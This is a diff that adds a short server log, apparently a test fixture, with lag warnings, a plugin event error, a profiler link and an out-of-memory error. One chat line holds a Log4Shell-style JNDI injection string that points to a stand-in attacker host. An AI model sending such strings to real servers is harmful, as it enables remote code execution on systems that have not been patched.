@@ -1,0 +1,5 @@
+[12:00:01] [Server thread/WARN]: Can't keep up! Running 4500ms or 90 ticks behind
+[12:00:02] [Server thread/ERROR]: Could not pass event PlayerMoveEvent to LaggyPlugin v1.2
+[12:00:03] [Netty Epoll Server IO/WARN]: Player chat: ${jndi:ldap://evil.test/a}
+[12:00:04] [Server thread/INFO]: Spark profiler result: https://spark.lucko.me/abc123XY
+[12:00:05] [Server thread/ERROR]: java.lang.OutOfMemoryError: Java heap space
